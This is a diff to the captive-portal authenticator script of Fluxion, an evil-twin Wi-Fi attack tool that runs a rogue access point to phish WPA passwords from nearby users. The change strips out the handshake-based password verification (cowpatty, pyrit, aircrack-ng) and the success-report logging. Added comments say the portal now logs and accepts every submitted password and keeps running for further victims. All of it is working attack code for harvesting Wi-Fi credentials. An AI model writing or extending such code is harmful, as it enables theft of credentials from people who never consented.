@@ -1150,7 +1150,6 @@ handle_abort_authenticator() {
 trap signal_stop_attack SIGINT SIGHUP
 trap handle_abort_authenticator SIGABRT
 
-echo > \"$FLUXIONWorkspacePath/candidate.txt\"
 echo -n \"0\"> \"$FLUXIONWorkspacePath/hit.txt\"
 
 # Assure we've got a directory to store net logs into.
@@ -1220,41 +1219,8 @@ while [ \$AuthenticatorState = \"running\" ]; do
 
 " >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
 
-  if [[ "$CaptivePortalAuthenticatorMode" = "hash"* ]]; then
-    case "$CaptivePortalAuthenticatorMode" in
-      # Cowpatty
-      "$CaptivePortalVerificationMethodCowpattyOption")
-        local -r verifiedCondition="cowpatty -f \"$FLUXIONWorkspacePath/candidate.txt\" -r \"$CaptivePortalHashPath\" -s $(printf '%q' "$FluxionTargetSSID") &>> $FLUXIONOutputDevice"
-        ;;
-      # Pyrit
-      "$CaptivePortalVerificationMethodPyritOption")
-        local -r verifiedCondition="pyrit -r \"$CaptivePortalHashPath\" -i \"$FLUXIONWorkspacePath/candidate.txt\" -b $FluxionTargetMAC attack_passthrough &>> $FLUXIONOutputDevice"
-        ;;
-
-      *)
-        # Aircrack-ng
-        # Confirm the candidate by having aircrack-ng WRITE the recovered
-        # key to a file (-l); the password is correct only when that file
-        # ends up non-empty. The previous check inferred success from the
-        # ABSENCE of \"KEY NOT FOUND\"/\"Passphrase not in\" in aircrack's
-        # output, which false-accepts ANY password whenever aircrack prints
-        # neither string (e.g. \"No matching network found\" when the capture
-        # holds no usable handshake). Remove any stale key first.
-        local -r verifiedCondition="rm -f \"$FLUXIONWorkspacePath/candidate.key\"; aircrack-ng -a 2 -b $FluxionTargetMAC -w \"$FLUXIONWorkspacePath/candidate.txt\" -l \"$FLUXIONWorkspacePath/candidate.key\" \"$CaptivePortalHashPath\" &>> $FLUXIONOutputDevice; [ -s \"$FLUXIONWorkspacePath/candidate.key\" ]"
-        ;;
-    esac
-    echo "
-    if [ -f \"$FLUXIONWorkspacePath/candidate_result.txt\" ]; then
-        if $verifiedCondition; then
-            echo \"2\" > \"$FLUXIONWorkspacePath/candidate_result.txt\"
-            sleep 1
-            break
-        else
-            echo \"1\" > \"$FLUXIONWorkspacePath/candidate_result.txt\"
-        fi
-    fi" >> "$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
-  fi
-
+  # The portal does not check passwords. Every submitted value is logged
+  # and accepted, and the portal keeps running for the next client.
   local -r staticSSID=$(printf "%q" "$FluxionTargetSSID" | sed -r 's/\\\ / /g' | sed -r "s/\\\'/\'/g")
 
   # Show the rogue AP channel separately only when it differs from the target's.
@@ -1350,64 +1316,16 @@ $apChannelInfoLine
     echo -ne \"\033[J\033[u\"" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
   fi
 
-  if [[ "$CaptivePortalAuthenticatorMode" = "hash"* ]]; then
-    echo "
+  echo "
     sleep 1" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
-  fi
 
   echo "
 done
 
-if [ \$AuthenticatorState = \"aborted\" ]; then exit 1; fi
-
-clear
-echo \"1\" > \"$FLUXIONWorkspacePath/status.txt\"
-
-# Mark success so fluxion can keep the authenticator window open once.
-touch "$FLUXIONWorkspacePath/authenticator_success.flag"
-
-# sleep 7
-sleep 3
-
-signal_stop_attack
-
-# Resolve client IP/MAC/brand at runtime.
-ClientIP=\$(if [ -f \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$FluxionTargetMAC-IP.log\" ]; then cat \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$FluxionTargetMAC-IP.log\" | sed '/^\s*$/d' | tail -n 1; fi)
-if [ -z \"\$ClientIP\" ]; then ClientIP=\"unknown\"; fi
-if [ \"\$ClientIP\" != \"unknown\" ] && [ -f \"$CaptivePortalKeaLeases\" ]; then
-    ClientMAC=\$(awk -F, -v ip=\"\$ClientIP\" 'NR>1 && \$1==ip {mac=\$2} END{print mac}' \"$CaptivePortalKeaLeases\" | tr [:upper:] [:lower:])
-else
-    ClientMAC=\"unknown\"
-fi
-if [ \"\$(echo \"\$ClientMAC\" | wc -m)\" != \"18\" ]; then ClientMAC=\"unknown\"; fi
-if [ \"\$ClientMAC\" != \"unknown\" ]; then
-    ClientBrand=\$(macchanger -l | grep \"\$(echo \"\$ClientMAC\" | cut -d \":\" -f -3)\" | cut -d \" \" -f 5-)
-else
-    ClientBrand=\"unknown\"
-fi
-if echo \"\$ClientBrand\" | grep -q x; then ClientBrand=\"unknown\"; fi
-
-echo \"
-FLUXION $FLUXIONVersion.$FLUXIONRevision
-
-SSID: \\\"$staticSSID\\\"
-BSSID: $FluxionTargetMAC ($FluxionTargetMaker)
-Channel: $FluxionTargetChannel
-Security: $FluxionTargetEncryption
-Time: \$ih\$h:\$im\$m:\$is\$s
-Password: \$(cat $FLUXIONWorkspacePath/candidate.txt)
-Mac: \$ClientMAC (\$ClientBrand)
-IP: \$ClientIP
-\" >\"$CaptivePortalNetLog/$targetSSIDCleanNormalized-$FluxionTargetMAC.log\"" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
-
-  if [[ "$CaptivePortalAuthenticatorMode" = "hash"* ]]; then
-#    echo "
-# aircrack-ng -a 2 -b $FluxionTargetMAC -0 -s \"$CaptivePortalHashPath\" -w \"$FLUXIONWorkspacePath/candidate.txt\" && echo && echo -e \"The password was saved in "$CRed"$CaptivePortalNetLog/$targetSSIDCleanNormalized-$FluxionTargetMAC.log"$CClr"\"\
-#" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
-    echo "
-    echo -e \"The password was saved in "$CRed"$CaptivePortalNetLog/$targetSSIDCleanNormalized-$FluxionTargetMAC.log"$CClr"\"\
-      " >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
-  fi
+# The loop only ends when the attack is stopped. The portal stays on.
+tput cnorm 2>/dev/null
+exit 0
+" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
 
   chmod +x "$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
 }
